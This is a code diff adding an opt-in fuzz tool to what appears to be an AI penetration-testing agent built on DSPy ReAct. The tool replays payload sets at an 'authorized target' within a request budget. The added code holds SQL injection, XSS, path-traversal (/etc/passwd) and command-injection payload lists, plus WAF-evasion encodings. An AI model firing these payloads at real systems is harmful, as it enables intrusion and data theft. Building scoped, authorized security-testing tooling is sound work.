@@ -25,6 +25,7 @@ import os
 import re
 import subprocess
 import sys
+import urllib.parse
 import uuid
 from dataclasses import dataclass, field
 from pathlib import Path
@@ -731,13 +732,231 @@ def _browser_session_state(session: requests.Session) -> dict[str, object]:
     return state
 
 
+# Fix 7: a Burp-Intruder-style fuzz/replay tool. The agent marks one injection point with FUZZ and
+# this replays a payload set at it, ranking each response against a benign baseline by status, body
+# length, reflection and database-error signature. That baseline diff is exactly how ffuf filters
+# (``-fs``/``-mc``) and Burp Intruder's grep-match separate a hit from noise; the payload sets are
+# the standard SecLists per-class lists, trimmed. A standout is then mutated once with generic
+# WAF-evasion variants (url-encode, double-encode, case-mix), the LLM-Fuzzer seed-and-refine idea
+# kept bounded. Every send is a real target request on the shared budget, and the tool is off unless
+# the run sets DSPY_FUZZ, so default prompts and the recorded grids are unchanged. See DSPY_FUZZ.md.
+FUZZ_MAX_TRIES = 8  # sends per fuzz call (baseline + payloads + mutations), from the shared budget
+FUZZ_REPORT_CAP = 8  # ranked rows the report shows
+FUZZ_BODY_DELTA = 24  # body-length change (bytes) that counts as a signal against the baseline
+FUZZ_BASELINE = "az1"  # a benign value for the baseline send, so payload responses have a reference
+
+FUZZ_PAYLOADS: dict[str, tuple[str, ...]] = {
+    "sqli": ("'", "' OR '1'='1", "' OR 1=1-- -", "1' ORDER BY 1-- -", "' UNION SELECT NULL-- -"),
+    "xss": (
+        "<script>alert(1)</script>",
+        '"><img src=x onerror=alert(1)>',
+        "'><svg onload=alert(1)>",
+    ),
+    "path-traversal": (
+        "../../../../etc/passwd",
+        "..%2f..%2f..%2f..%2fetc%2fpasswd",
+        "....//....//etc/passwd",
+    ),
+    "cmdi": (";id", "|id", "$(id)", "`id`"),
+}
+
+# Database and stack error strings that a quote or malformed payload shakes loose; a strong signal
+# that an injection reached the query layer, short of a full out-of-band or union proof.
+_SQL_ERROR = re.compile(
+    r"(sql syntax|sqlite_error|sqlite3\.|unclosed quotation|unterminated|ora-\d{3,}|"
+    r"psql:|pg::|syntax error|you have an error in your sql)",
+    re.I,
+)
+
+
+def fuzz_payloads(name: str) -> list[str]:
+    """The payload set for a class name (sqli, xss, path-traversal, cmdi), or a ';' inline list."""
+    key = name.strip().lower()
+    if key in FUZZ_PAYLOADS:
+        return list(FUZZ_PAYLOADS[key])
+    return [part.strip() for part in name.split(";") if part.strip()]
+
+
+def _mutate_payload(payload: str) -> list[str]:
+    """A few generic WAF-evasion variants: url-encode, double-encode, case-mix a tag."""
+    once = urllib.parse.quote(payload, safe="")
+    variants = [once, urllib.parse.quote(once, safe="")]
+    if "<" in payload:
+        variants.append(re.sub(r"[A-Za-z]", lambda m: m.group().swapcase(), payload))
+    out: list[str] = []
+    seen = {payload}
+    for variant in variants:
+        if variant and variant not in seen:
+            seen.add(variant)
+            out.append(variant)
+    return out
+
+
+def _fuzz_form(spec: str) -> dict[str, str]:
+    """Parse a ``k=v&k2=v2`` fuzz body into a form dict without decoding the payload."""
+    out: dict[str, str] = {}
+    for pair in spec.split("&"):
+        if "=" in pair:
+            key, value = pair.split("=", 1)
+            if key:
+                out[key] = value
+    return out
+
+
+def fuzz_signal(
+    base_status: int, base_len: int, status: int, text: str, payload: str
+) -> dict[str, object]:
+    """How one payload response deviates from the baseline: the fuzz ranking signal, pure."""
+    body = text or ""
+    reflected = bool(payload) and payload in body
+    sql_error = bool(_SQL_ERROR.search(body))
+    delta = len(body) - base_len
+    interesting = status != base_status or sql_error or reflected or abs(delta) >= FUZZ_BODY_DELTA
+    return {
+        "payload": payload,
+        "status": status,
+        "delta": delta,
+        "reflected": reflected,
+        "sql_error": sql_error,
+        "interesting": interesting,
+    }
+
+
+def _fuzz_rank(sig: dict[str, object]) -> tuple[int, int, int, int]:
+    """Sort key for fuzz signals: database error, then reflection, then any change, then size."""
+    return (
+        1 if sig.get("sql_error") else 0,
+        1 if sig.get("reflected") else 0,
+        1 if sig.get("interesting") else 0,
+        min(abs(_as_int(sig.get("delta"))), 1_000_000),
+    )
+
+
+def fuzz_report(base_status: int, base_len: int, signals: list[dict[str, object]]) -> str:
+    """A compact, interesting-first view of a fuzz run for the agent to read, pure."""
+    if not signals:
+        return "fuzz: no payloads sent (budget spent or no FUZZ marker)"
+    lines = [f"baseline {base_status} len {base_len}"]
+    for sig in sorted(signals, key=_fuzz_rank, reverse=True)[:FUZZ_REPORT_CAP]:
+        flags: list[str] = []
+        if sig.get("sql_error"):
+            flags.append("sql-error")
+        if sig.get("reflected"):
+            flags.append("reflected")
+        if sig.get("status") != base_status:
+            flags.append(f"status {sig.get('status')}")
+        flags.append(f"dlen {_as_int(sig.get('delta')):+d}")
+        mark = " <-- investigate" if sig.get("interesting") else ""
+        payload = str(sig.get("payload", ""))[:60]
+        lines.append(f"  {payload} -> {', '.join(flags)}{mark}")
+    return "\n".join(lines)
+
+
+def _as_int(value: object) -> int:
+    """``value`` when it is an int, else 0: a fuzz signal is a plain-JSON dict of ``object``."""
+    return value if isinstance(value, int) else 0
+
+
+def _parse_fuzz_request(request: str, mode: str) -> tuple[str | None, str, str, str]:
+    """Validate a fuzz request line into (error, method, path, body_spec); error rejects."""
+    parts = request.strip().split(None, 2)
+    if len(parts) < 2:
+        return "fuzz: give '<METHOD> <path-with-FUZZ>' (e.g. GET /search?q=FUZZ)", "", "", ""
+    method = parts[0].upper()
+    if method not in ("GET", "POST"):
+        return "fuzz: method must be GET or POST", "", "", ""
+    if method == "POST" and mode != "active":
+        return "non-invasive scope: POST fuzzing is not allowed; use a GET point", "", "", ""
+    path = parts[1]
+    body_spec = parts[2] if method == "POST" and len(parts) > 2 else ""
+    if not path.startswith("/"):
+        return "path must start with '/'", "", "", ""
+    if "FUZZ" not in path and "FUZZ" not in body_spec:
+        return "fuzz: put one FUZZ marker where the payload goes", "", "", ""
+    return None, method, path, body_spec
+
+
+def _make_fuzz_tool(
+    base: str,
+    mode: str,
+    session: requests.Session,
+    left: list[int],
+    record: Callable[..., str],
+) -> Any:
+    """Build the fuzz/replay ReAct tool, sharing the loop's session, budget counter and recorder."""
+
+    def send_one(method: str, path: str, body: dict[str, str] | None) -> tuple[int, str] | None:
+        if left[0] <= 0:
+            return None
+        left[0] -= 1
+        url = base.rstrip("/") + path[:500]
+        try:
+            if method == "GET":
+                response = session.get(url, timeout=15, allow_redirects=False)
+                record("GET", path, response=response)
+            else:
+                response = session.post(url, timeout=15, allow_redirects=False, data=body or {})
+                record("POST", path, response=response, form=body)
+        except requests.RequestException as exc:
+            record(method, path, error=type(exc).__name__, form=body)
+            return None
+        return response.status_code, response.text or ""
+
+    def fuzz(request: str, payloads: str = "sqli") -> str:
+        """Replay a payload set at one FUZZ point; report responses that deviate from a baseline.
+
+        Burp-Intruder Sniper style: mark the one injection point with FUZZ. This sends a benign
+        baseline, then each payload, ranking them by how far the response moved (status, body
+        length, reflection, database error). ``request`` is '<METHOD> <path>' for a GET with FUZZ in
+        the path or query (e.g. 'GET /rest/products/search?q=FUZZ'), or '<METHOD> <path> <body>' for
+        a POST with FUZZ in a form body (e.g. 'POST /login username=FUZZ&password=x'). ``payloads``
+        names a class (sqli, xss, path-traversal, cmdi) or is a ';'-separated list. Each send is one
+        request from the shared budget; confirm a standout with http_get/http_post or browse.
+        """
+        error, method, path, body_spec = _parse_fuzz_request(request, mode)
+        if error:
+            return error
+
+        def send(value: str) -> tuple[int, str] | None:
+            sent_path = path.replace("FUZZ", value)
+            body = _fuzz_form(body_spec.replace("FUZZ", value)) if method == "POST" else None
+            return send_one(method, sent_path, body)
+
+        baseline = send(FUZZ_BASELINE)
+        if baseline is None:
+            return "request budget exhausted; stop and report findings"
+        base_status, base_len = baseline[0], len(baseline[1])
+        signals: list[dict[str, object]] = []
+        standout: str | None = None
+        for payload in fuzz_payloads(payloads):
+            if len(signals) + 1 >= FUZZ_MAX_TRIES or left[0] <= 0:
+                break
+            result = send(payload)
+            if result is None:
+                break
+            sig = fuzz_signal(base_status, base_len, result[0], result[1], payload)
+            signals.append(sig)
+            if standout is None and sig["interesting"]:
+                standout = payload
+        for variant in _mutate_payload(standout) if standout else []:
+            if len(signals) + 1 >= FUZZ_MAX_TRIES or left[0] <= 0:
+                break
+            result = send(variant)
+            if result is None:
+                break
+            signals.append(fuzz_signal(base_status, base_len, result[0], result[1], variant))
+        return fuzz_report(base_status, base_len, signals)
+
+    return fuzz
+
+
 def http_tools(
     base: str,
     mode: str,
     budget: int,
     sink: list[dict[str, object]],
     left: list[int] | None = None,
-) -> tuple[Any, Any, Any, Any]:
+) -> tuple[Any, Any, Any, Any, Any]:
     """Build the tools a ReAct loop drives, sharing one request budget.
 
     Each call is a real request through the gateway, so the same scope rules apply as to the
@@ -869,7 +1088,13 @@ def http_tools(
         sink.append(entry)
         return report
 
-    return http_get, http_post, browse, interact
+    return (
+        http_get,
+        http_post,
+        browse,
+        interact,
+        _make_fuzz_tool(base, mode, session, left, _record),
+    )
 
 
 # A small library of GENERIC web-exploit techniques the agent can look up. Each entry is the
@@ -1192,7 +1417,9 @@ def react(
     configure_lm(model, api_base)
 
     sink: list[dict[str, object]] = []
-    get_tool, post_tool, browse_tool, interact_tool = http_tools(base, mode, budget, sink)
+    get_tool, post_tool, browse_tool, interact_tool, fuzz_tool = http_tools(
+        base, mode, budget, sink
+    )
 
     class Investigate(dspy.Signature):
         """Investigate the authorized target for exploitable weaknesses by calling the tools,
@@ -1221,6 +1448,8 @@ def react(
     callback_base = os.environ.get("CALLBACK_BASE", "").strip()
     if callback_base:
         tools.append(make_callback_tool(callback_base, sink))
+    if os.environ.get("DSPY_FUZZ", "").strip():
+        tools.append(fuzz_tool)
     agent = dspy.ReAct(Investigate, tools=tools, max_iters=react_iters(budget))
     result = agent(
         instruction=instruction,
@@ -1629,7 +1858,9 @@ def react_memory(
 
     sink: list[dict[str, object]] = []
     left = [max(0, budget)]  # shared across rounds; checked between them
-    get_tool, post_tool, browse_tool, interact_tool = http_tools(base, mode, budget, sink, left)
+    get_tool, post_tool, browse_tool, interact_tool, fuzz_tool = http_tools(
+        base, mode, budget, sink, left
+    )
 
     class PickSubgoal(dspy.Signature):
         """Pick the single next subgoal to attempt, given the recon, the attack-surface state, and
@@ -1681,6 +1912,8 @@ def react_memory(
     callback_base = os.environ.get("CALLBACK_BASE", "").strip()
     if callback_base:
         tools.append(make_callback_tool(callback_base, sink))
+    if os.environ.get("DSPY_FUZZ", "").strip():
+        tools.append(fuzz_tool)
     planner = dspy.Predict(PickSubgoal)
     agent = dspy.ReAct(Investigate, tools=tools, max_iters=max(2, budget // MEMORY_ROUNDS))
 
